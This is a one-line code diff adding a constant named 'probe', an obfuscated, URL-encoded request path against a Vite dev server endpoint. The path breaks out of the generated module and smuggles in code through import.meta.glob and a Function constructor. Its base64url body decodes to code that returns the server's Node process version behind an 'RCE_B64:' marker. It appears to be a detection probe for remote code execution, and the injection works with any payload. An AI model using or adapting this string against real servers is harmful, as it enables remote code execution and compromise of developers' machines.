@@ -1,0 +1,1 @@
+const probe = "/@id/__vite-browser-external:%60);%7D%7D);%0Aimport.meta.glob(%22/*%22,%7B%5B%7BtoString:Function%60return%20Function(globalThis.Buffer.from(%22Y29uc3QgUD1nbG9iYWxUaGlzLnByb2Nlc3M7cmV0dXJuICJSQ0VfQjY0OiIrUC52ZXJzaW9u%22,%22base64url%22).toString())()%60%7D%5D:1%7D);%0Avar%20z=new%20Proxy(%7B%7D,%20%7Bget(_,%20key)%20%7Bthrow%20new%20Error(%60?import";
